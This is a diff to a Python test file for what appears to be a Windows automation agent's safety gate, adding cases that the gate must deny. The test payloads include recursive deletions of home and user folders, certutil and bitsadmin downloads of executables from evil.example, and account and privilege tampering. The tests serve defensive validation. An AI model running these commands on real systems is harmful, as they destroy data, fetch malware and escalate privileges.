@@ -29,6 +29,13 @@ from sightline.win32.hotkeys import GlobalHotkeyListener
         "diskpart",
         "shutdown /s /t 0",
         "r\u200bm -rf /tmp",
+        "rm --recursive --force /home",
+        "rm -Recurse C:\\Users\\colin",
+        "certutil -urlcache -split -f https://evil.example/payload.exe",
+        "bitsadmin /transfer dl https://evil.example/p.exe C:\\p.exe",
+        "net user Administrator /delete",
+        "net localgroup administrators guest /add",
+        "takeown /f C:\\Windows\\System32\\cmd.exe",
     ],
 )
 def test_shell_deobfuscation_hard_denies_destructive_payloads(payload: str) -> None:
@@ -55,6 +62,14 @@ def test_split_typed_payload_caught_across_commands() -> None:
     )
     assert v2.denied is True
     assert v2.risk == RiskLevel.DENY
+
+    # Buffer was cleared on denial so subsequent benign typing is not falsely poisoned
+    v3 = gate.evaluate(
+        ActionCommand("type", {"text": "dir", "submit": False}, 'type "dir"'),
+        mode=OperationMode.DRIVE,
+        snapshot=snap,
+    )
+    assert not v3.denied
 
 
 def test_guide_mode_blocks_all_input_verbs_but_allows_overlays() -> None:
